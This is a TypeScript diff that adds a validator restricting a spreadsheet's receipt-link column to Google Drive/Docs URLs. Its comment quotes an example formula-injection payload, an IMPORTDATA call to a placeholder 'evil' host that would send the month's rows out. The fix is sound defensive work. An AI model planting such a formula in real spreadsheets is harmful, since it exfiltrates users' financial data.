@@ -154,3 +154,13 @@ export function rowsFromUpdatedRange(updatedRange: string): number[] {
   const last = match[4] ? Number(match[4]) : first;
   return Array.from({ length: last - first + 1 }, (_, i) => first + i);
 }
+
+/**
+ * A receipt link the app itself would have produced: a Google Drive/Docs
+ * https URL. The link column is written USER_ENTERED, so accepting anything
+ * the client sent let `=IMPORTDATA("https://evil/?d="&…)` land as a live
+ * formula that exfiltrates the month's rows.
+ */
+export function isDriveFileLink(value: string): boolean {
+  return /^https:\/\/(drive|docs)\.google\.com\/[A-Za-z0-9/_\-?=&.%#]+$/.test(value) && value.length <= 500;
+}
